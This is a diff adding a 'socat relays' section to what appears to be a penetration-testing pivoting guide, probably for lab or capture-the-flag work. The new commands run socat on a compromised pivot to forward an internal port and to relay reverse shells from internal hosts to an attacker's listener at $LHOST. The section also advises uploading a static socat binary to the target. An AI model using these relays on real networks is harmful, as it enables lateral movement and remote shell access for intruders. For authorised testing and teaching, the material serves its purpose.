@@ -151,6 +151,21 @@ sudo sshuttle -r $U@$TARGET 172.16.0.0/24 10.10.10.0/24
 
 Now use normal tools against `172.16.0.x` directly.
 
+### socat relays (single-port forward without SSH)
+
+When you only have command execution on the pivot and no SSH/agent yet, `socat` forwards individual ports:
+
+```bash
+# On the pivot: expose internal 172.16.0.20:80 on pivot 0.0.0.0:8080
+socat TCP-LISTEN:8080,reuseaddr,fork TCP:172.16.0.20:80
+
+# On the pivot: relay reverse shells from internal hosts to your Kali listener
+# (internal target connects to PIVOT_IP:4444 -> forwarded to LHOST:4444)
+socat TCP-LISTEN:4444,reuseaddr,fork TCP:$LHOST:4444
+```
+
+Upload a static `socat` binary if the pivot does not have it (`apt-get download socat` is not enough on the target; carry a static build or use `ligolo-ng`/`chisel`). For a Windows pivot, use `netsh portproxy` (section 6) or `chisel.exe`.
+
 ---
 
 ## 5. Proxychains
